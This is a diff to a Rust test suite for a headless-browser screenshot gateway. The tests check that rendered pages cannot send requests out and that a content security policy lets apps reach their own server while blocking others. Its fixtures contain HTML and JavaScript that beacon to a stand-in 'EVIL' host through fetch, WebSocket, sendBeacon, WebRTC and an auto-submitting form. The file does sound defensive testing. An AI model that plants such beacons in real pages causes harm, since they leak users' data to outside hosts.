@@ -6,6 +6,7 @@ use std::sync::atomic::{AtomicUsize, Ordering};
 use std::sync::{Arc, Mutex};
 
 use karta_gateway::screenshot::{Page, take, take_logged};
+use karta_gateway::web::page_policy;
 
 fn no_chrome() -> bool {
     let missing = karta_tools::find_browser().is_none();
@@ -24,13 +25,16 @@ struct Server {
 
 impl Server {
     fn start(page: String) -> Self {
+        Self::with_header(page, String::new())
+    }
+    fn with_header(page: String, header: String) -> Self {
         let l = TcpListener::bind("127.0.0.1:0").unwrap();
         let port = l.local_addr().unwrap().port();
         let seen: Arc<Mutex<Vec<String>>> = Arc::default();
         let log = seen.clone();
         std::thread::spawn(move || {
             for mut c in l.incoming().flatten() {
-                let (page, log) = (page.clone(), log.clone());
+                let (page, header, log) = (page.clone(), header.clone(), log.clone());
                 // Chrome also opens connections it doesn't use yet.
                 std::thread::spawn(move || {
                     let mut buf = [0; 8192];
@@ -41,7 +45,7 @@ impl Server {
                     let body = if line.starts_with("GET / ") { page.as_str() } else { "ok" };
                     let _ = write!(
                         c,
-                        "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                        "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\n{header}Connection: close\r\n\r\n{body}",
                         body.len()
                     );
                 });
@@ -75,8 +79,7 @@ const LEAKY: &str = r#"<!doctype html><link rel=stylesheet href="http://EVIL/css
 <iframe src="http://EVIL/frame"></iframe><script src="http://EVIL/js"></script>
 <script>fetch("http://EVIL/fetch", {mode: "no-cors"}); new WebSocket("ws://EVIL/ws"); navigator.sendBeacon("http://EVIL/b", "x");
 const c = new RTCPeerConnection({iceServers: [{urls: "stun:127.0.0.1:UDP"}]}); c.createDataChannel("x");
-c.createOffer().then(o => c.setLocalDescription(o));</script>
-<form action="http://EVIL/form" id=f></form><script>setTimeout(() => f.submit(), 500)</script><h1>Report</h1>"#;
+c.createOffer().then(o => c.setLocalDescription(o));</script><h1>Report</h1>"#;
 
 fn leaky(evil: &Server, udp: u16) -> String {
     LEAKY.replace("EVIL", &evil.host()).replace("UDP", &udp.to_string())
@@ -96,6 +99,24 @@ async fn a_file_cannot_send_anything_out() {
     assert!(shot.png.starts_with(b"\x89PNG"));
     assert_eq!((evil.requests(), packets.load(Ordering::SeqCst)), (vec![], 0));
     assert_eq!(shot.blocked, vec![evil.host()]);
+}
+
+#[tokio::test]
+async fn a_form_cannot_send_anything_out() {
+    if no_chrome() {
+        return;
+    }
+    let evil = Server::start(String::new());
+    let dir = tempfile::tempdir().unwrap();
+    let file = dir.path().join("form.html");
+    let page =
+        r#"<form action="http://EVIL/form" id=f></form><script>setTimeout(() => f.submit(), 500)</script>"#;
+    std::fs::write(&file, page.replace("EVIL", &evil.host())).unwrap();
+    // Chrome sometimes takes no picture of a page that leaves by itself.
+    if let Some(shot) = take(Page::File(&file)).await {
+        assert_eq!(shot.blocked, vec![evil.host()]);
+    }
+    assert_eq!(evil.requests(), Vec::<String>::new());
 }
 
 #[tokio::test]
@@ -142,4 +163,36 @@ async fn a_page_loads_its_own_files_but_not_hidden_ones() {
         assert!(!served.iter().any(|l| l.contains(refused) && l.starts_with("200")), "{served:?}");
     }
     assert!(shot.blocked.is_empty(), "{:?}", shot.blocked); // Chrome's own traffic must not show up
+}
+
+/// How the gateway sends pages to the owner's browser.
+fn with_policy(page: String) -> Server {
+    Server::with_header(page, format!("Content-Security-Policy: {}\r\n", page_policy("http://box.test")))
+}
+
+#[tokio::test]
+async fn an_app_still_works_under_the_page_policy() {
+    if no_chrome() {
+        return;
+    }
+    let app = with_policy(
+        r#"<script>fetch("/api"); new WebSocket("ws://" + location.host + "/live")</script><script src="/app.js"></script>"#
+            .into(),
+    );
+    take(Page::Port(app.port)).await.unwrap();
+    for wanted in ["GET /api", "GET /live", "GET /app.js"] {
+        assert!(app.requests().iter().any(|r| r.starts_with(wanted)), "{wanted}: {:?}", app.requests());
+    }
+}
+
+#[tokio::test]
+async fn the_page_policy_alone_stops_requests() {
+    if no_chrome() {
+        return;
+    }
+    let evil = Server::start(String::new());
+    let app = with_policy(leaky(&evil, 9));
+    let shot = take(Page::Port(app.port)).await.unwrap();
+    // Nothing even got as far as our refusing proxy.
+    assert_eq!((shot.blocked, evil.requests()), (vec![], vec![]));
 }
